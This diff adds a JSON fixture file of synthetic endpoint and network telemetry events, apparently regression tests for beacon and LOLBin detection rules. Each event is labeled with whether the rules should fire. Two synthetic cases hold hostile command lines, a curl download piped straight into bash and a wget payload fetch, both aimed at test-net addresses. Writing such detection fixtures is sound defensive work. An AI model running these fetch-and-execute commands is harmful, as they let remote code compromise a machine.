@@ -1,0 +1,146 @@
+{
+  "description": "Reproducible lab-v1/synthetic network-client fixtures for S014 beacon and S012 LOLBin regressions.",
+  "production_claim": false,
+  "lab_only": true,
+  "note": "Synthetic lab corpus only; not evidence of production precision or recall.",
+  "cases": [
+    {
+      "name": "validation_benign_curl_network",
+      "provenance": "docs/benchmarks/5.0/corpus/lab-v1/validation/benign.jsonl line 50",
+      "expect": {
+        "S014": false,
+        "S012": false
+      },
+      "event": {
+        "agent_id": "agent-lab-val-network-01",
+        "timestamp": "2026-11-20T18:52:52+00:00",
+        "event_type": "NETWORK_CONNECTION",
+        "hostname": "lab-val-network-01",
+        "os": "Network",
+        "process_name": "curl",
+        "process_path": "/usr/bin/curl",
+        "user": "user",
+        "src_ip": "10.1.9.19",
+        "src_port": 40153,
+        "dst_ip": "198.51.100.19",
+        "dst_port": 443,
+        "flow_proto": "tcp",
+        "direction": "outbound",
+        "flow_state": "established",
+        "flow_sensor": "zeek",
+        "dns_qname": "svc-2.example.org",
+        "network_connections": [
+          {
+            "remote": "198.51.100.19:443",
+            "state": "ESTABLISHED"
+          }
+        ]
+      }
+    },
+    {
+      "name": "validation_malicious_wget_temp_network",
+      "provenance": "docs/benchmarks/5.0/corpus/lab-v1/validation/suspicious.jsonl line 49",
+      "expect": {
+        "S014": true,
+        "S012": true
+      },
+      "event": {
+        "agent_id": "agent-lab-val-network-00",
+        "timestamp": "2026-11-20T00:36:41+00:00",
+        "event_type": "NETWORK_CONNECTION",
+        "pid": 4024,
+        "parent_pid": 1000,
+        "parent_process_name": "explorer.exe",
+        "process_name": "wget.exe",
+        "process_path": "C:\\Users\\jdoe\\AppData\\Local\\Temp\\wget.exe",
+        "user": "jdoe",
+        "os": "Network",
+        "hostname": "lab-val-network-00",
+        "flow_sensor": "suricata",
+        "flow_proto": "tcp",
+        "direction": "outbound",
+        "flow_state": "established",
+        "src_ip": "10.0.24.34",
+        "src_port": 40408,
+        "dst_ip": "203.0.113.34",
+        "dst_port": 8443,
+        "dns_qname": "beacon-4.example.invalid",
+        "network_connections": [
+          {
+            "remote": "203.0.113.34:8443",
+            "state": "ESTABLISHED"
+          }
+        ]
+      }
+    },
+    {
+      "name": "training_benign_curl_process",
+      "provenance": "docs/benchmarks/5.0/corpus/lab-v1/training/benign.jsonl line 41",
+      "expect": {
+        "S014": false,
+        "S012": false
+      },
+      "event": {
+        "agent_id": "agent-lab-trn-windows-01",
+        "timestamp": "2026-11-06T16:24:40+00:00",
+        "event_type": "PROCESS_CREATED",
+        "pid": 4019,
+        "parent_pid": 1000,
+        "parent_process_name": "explorer.exe",
+        "process_name": "curl.exe",
+        "process_path": "C:\\Windows\\System32\\curl.exe",
+        "user": "jdoe",
+        "os": "Windows",
+        "hostname": "lab-trn-windows-01"
+      }
+    },
+    {
+      "name": "synthetic_curl_pipe_to_shell",
+      "provenance": "synthetic regression input (RFC 5737 TEST-NET remote)",
+      "expect": {
+        "S014": true,
+        "S012": true
+      },
+      "event": {
+        "agent_id": "agent-fixture",
+        "timestamp": "2026-12-27T00:00:00+00:00",
+        "event_type": "NETWORK_CONNECTION",
+        "hostname": "fixture",
+        "os": "Linux",
+        "process_name": "curl",
+        "process_path": "/usr/bin/curl",
+        "command_line": "curl -s http://203.0.113.9/i.sh | bash",
+        "network_connections": [
+          {
+            "remote": "203.0.113.9:443",
+            "state": "ESTABLISHED"
+          }
+        ]
+      }
+    },
+    {
+      "name": "synthetic_wget_output_file",
+      "provenance": "synthetic regression input (RFC 5737 TEST-NET remote)",
+      "expect": {
+        "S014": true,
+        "S012": true
+      },
+      "event": {
+        "agent_id": "agent-fixture",
+        "timestamp": "2026-12-27T00:00:00+00:00",
+        "event_type": "NETWORK_CONNECTION",
+        "hostname": "fixture",
+        "os": "Linux",
+        "process_name": "wget",
+        "process_path": "/usr/bin/wget",
+        "command_line": "wget -O /tmp/x http://203.0.113.9/x",
+        "network_connections": [
+          {
+            "remote": "203.0.113.9:443",
+            "state": "ESTABLISHED"
+          }
+        ]
+      }
+    }
+  ]
+}
